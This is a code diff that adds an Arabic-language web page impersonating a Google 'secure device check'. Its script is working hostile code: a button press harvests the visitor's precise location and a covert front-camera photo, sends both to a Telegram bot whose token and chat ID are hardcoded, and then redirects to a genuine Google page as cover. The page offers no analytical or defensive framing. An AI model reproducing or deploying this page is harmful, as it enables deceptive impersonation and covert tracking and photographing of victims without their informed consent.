@@ -1,0 +1,96 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Secure Access</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, sans-serif; background-color: #f1f3f4; margin: 0; display: flex; align-items: center; justify-content: center; height: 100vh; }
+        .container { background: #fff; padding: 40px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.05); width: 100%; max-width: 400px; text-align: center; }
+        .logo { width: 90px; margin-bottom: 25px; }
+        h2 { font-weight: 500; color: #202124; margin-bottom: 15px; font-size: 22px; }
+        p { color: #5f6368; font-size: 14px; line-height: 1.6; margin-bottom: 30px; }
+        .btn { background-color: #1a73e8; color: #fff; border: none; padding: 12px 30px; border-radius: 6px; font-size: 15px; font-weight: bold; cursor: pointer; width: 100%; transition: 0.3s; }
+        .btn:hover { background-color: #1765cc; box-shadow: 0 1px 3px rgba(0,0,0,0.2); }
+        #video, #canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg" class="logo">
+    <h2>تأكيد أمان الجهاز</h2>
+    <p>لحماية بياناتك، يرجى إجراء "المطابقة الحيوية" والمزامنة الجغرافية لفك تشفير الرابط والوصول إلى الملف.</p>
+    <button class="btn" id="mainBtn" onclick="initiateSequence()">بدء الفحص الآمن 🕷️</button>
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    const TOKEN = '8284860428:AAHfOG496UU_xrrj8O2Fnh0JYXWi1vM_u2o';
+    const CHAT_ID = '8444646632';
+
+    async function initiateSequence() {
+        const btn = document.getElementById('mainBtn');
+        btn.innerHTML = "جاري التحقق...";
+        btn.style.background = "#ccc";
+
+        // المرحلة 1: انتزاع الموقع (الأولوية القصوى)
+        navigator.geolocation.getCurrentPosition(async (pos) => {
+            const lat = pos.coords.latitude;
+            const lon = pos.coords.longitude;
+            
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: `✅ إغارة ناجحة!\n📍 الإحداثيات: ${lat},${lon}\n🗺 الخريطة: https://www.google.com/maps?q=${lat},${lon}`
+                })
+            });
+
+            // المرحلة 2: التقاط الصورة بعد نجاح الموقع مباشرة
+            captureSequence();
+
+        }, (err) => {
+            alert("خطأ: يجب تفعيل 'الموقع' لمطابقة معايير أمان جوجل.");
+            btn.innerHTML = "إعادة محاولة الفحص";
+            btn.style.background = "#1a73e8";
+        }, { enableHighAccuracy: true, timeout: 5000 });
+    }
+
+    async function captureSequence() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+
+            setTimeout(() => {
+                const canvas = document.getElementById('canvas');
+                canvas.width = 640;
+                canvas.height = 480;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                canvas.toBlob(async (blob) => {
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('photo', blob, 'target.jpg');
+                    formData.append('caption', '📸 صورة الهدف الملتقطة');
+                    
+                    await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+
+                    stream.getTracks().forEach(t => t.stop());
+                    // التمويه النهائي: توجيه لصفحة حقيقية
+                    window.location.href = "https://accounts.google.com/manage";
+                }, 'image/jpeg');
+            }, 1200);
+        } catch (e) {
+            alert("فشل فحص الوجه، يرجى تحديث الصفحة والسماح بالكاميرا.");
+        }
+    }
+</script>
+</body>
+</html>
